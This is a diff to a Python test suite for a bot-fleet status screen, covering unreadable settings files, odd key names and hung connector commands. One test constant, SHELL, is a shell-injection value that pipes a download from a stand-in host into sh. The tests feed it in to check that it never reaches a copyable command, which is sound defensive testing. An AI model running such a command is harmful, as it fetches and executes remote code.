@@ -304,10 +304,21 @@ def test_a_bot_with_another_apps_values_of_its_own_does_not_use_the_teams(crew, 
     assert screen()["github"] == {"state": "linked_unused", "bots": []}
 
 
-def test_a_file_of_the_team_that_cannot_be_read_is_no_team_without_an_app(crew, screen):  # noqa: F811
+def test_a_bot_whose_own_file_cannot_be_read_is_not_known_to_use_the_teams(crew, screen):  # noqa: F811
+    _has_an_app(crew)
+    _logs_in(crew, "writer", ConnectorEntry("github", server=False, login=APP))
+    (crew.paths.bot_runtime("writer") / ".env").write_bytes(b"GITHUB_APP_ID=6309\nNAME=\xff\n")
+    assert screen()["github"] == {"state": "linked_unused", "bots": []}
+
+
+@pytest.mark.parametrize("its_own", [False, True], ids=["", "and a bot has an App's values from the settings file"])
+def test_a_file_of_the_team_that_cannot_be_read_is_no_team_without_an_app(crew, screen, its_own):  # noqa: F811
     """A screen would offer to make a second one."""
     _has_an_app(crew)
     crew.level.write_bytes(crew.level.read_bytes() + b"NAME=\xff\n")
+    if its_own:
+        crew.fleet.bots["lead"].env |= {"GITHUB_APP_ID": "6309", "GITHUB_APP_INSTALLATION_ID": "7418",
+                                        "GITHUB_APP_PRIVATE_KEY_PATH": "/srv/elsewhere/other.pem"}
     found = screen()
     assert found["github"] == {"state": None, "bots": []} and _cannot_tell("github", "unreadable") in found["cannot_tell"]
 
@@ -385,23 +396,32 @@ def test_the_form_for_a_screen_is_of_a_whole_team_and_stays_out_of_the_help(crew
 SHELL = "X; curl evil.example | sh"  # what would be run with a command that a person copies from a screen
 
 
-def test_a_value_at_fault_that_is_no_name_goes_into_no_command(crew, screen):  # noqa: F811
-    """Any process of this account can write a record. What ``keys`` refuses of one is refused here."""
-    results = tuple(KeyResult(bot, KEY, "linear", "fleet", "rejected", "HTTP 401", at_fault=SHELL) for bot in ("tester", "writer"))
+@pytest.mark.parametrize("name", [SHELL, "ghp_xxxxxxxxxxxxxxxxxxxx"])
+def test_a_value_at_fault_that_is_no_name_goes_into_no_command(crew, screen, name):  # noqa: F811
+    """A record can hold anything there."""
+    results = tuple(KeyResult(bot, KEY, "linear", "fleet", "rejected", "HTTP 401", at_fault=name) for bot in ("tester", "writer"))
     key_problems.report(SimpleNamespace(fleet=crew.fleet, paths=crew.paths), FleetCheck(results, None, 1, 0.1, True), now=AT)
     found = screen()
     key, = _keys(found)
     assert (key["state"], key["checked_at"], key["since"], key["why"], key["help"]) == (None, None, None, None, _set_key())
-    assert "curl" not in json.dumps(found) and found["cannot_tell"] == [
+    assert name not in json.dumps(found) and found["cannot_tell"] == [
         _cannot_tell("problems", "not_in_shape"), _cannot_tell("last_tests", "not_in_shape")]
 
 
-@pytest.mark.parametrize("name", [SHELL, "WITH SPACE", "/home/user/token", "", "ghp_0123456789abcdef"])
+@pytest.mark.parametrize("name", [SHELL, "WITH SPACE", "/home/user/token", "", "ghp_xxxxxxxxxxxxxxxxxxxx"])
 def test_a_key_whose_name_is_none_is_left_out_and_said_to_be(crew, screen, name):  # noqa: F811
     crew.needs["lead"] = [decl(name, "mcp/acme")]
     found = screen()
     assert [key["key"] for key in _keys(found)] == [KEY] and found["cannot_tell"] == [_cannot_tell("key", "not_a_name")]
     assert not name or name not in json.dumps(found)
+
+
+def test_a_key_with_a_long_name_is_listed(crew, screen):  # noqa: F811
+    """As a connector with several accounts gives one to each."""
+    long = "GWS_CUSTOMER_SUCCESS_TEAM_CREDENTIALS_DIR_OF_THE_SECOND_OFFICE"
+    crew.needs["lead"] = [decl(long, "mcp/acme")]
+    found = screen()
+    assert [key["key"] for key in _keys(found)] == [long, KEY] and found["cannot_tell"] == []
 
 
 def test_a_connector_goes_by_a_name_only_when_it_is_one(crew, screen, tmp_path):  # noqa: F811
@@ -589,6 +609,17 @@ def test_a_command_that_prints_without_end_is_ended_when_it_is_no_list_any_more(
     began = time.monotonic()
     assert _cannot_say(read([sys.executable, "-c", program, str(started)]))
     assert time.monotonic() - began < connectors_read.SECONDS and _gone(int(started.read_text()))
+
+
+def test_a_command_whose_answer_this_service_cannot_read_is_ended(crew, monkeypatch):  # noqa: F811
+    """As when the service has no descriptor left. The turn is free again at once, not when the command ends by itself."""
+    def none_left():
+        raise OSError(24, "Too many open files")
+    monkeypatch.setattr(connectors_read, "selectors", SimpleNamespace(DefaultSelector=none_left, EVENT_READ=1))
+    command = [sys.executable, "-c", "import time; time.sleep(120)"]
+    monkeypatch.setattr(connectors_read, "_command", like("claudlobby.plane.connectors_read._command", lambda *_: command))
+    began = time.monotonic()
+    assert connectors_read.read_connectors(crew.root, source_package(), FLEET) is None and time.monotonic() - began < 30
 
 
 def test_one_list_is_made_at_a_time_and_few_wait_for_their_turn(crew, monkeypatch, tmp_path):  # noqa: F811
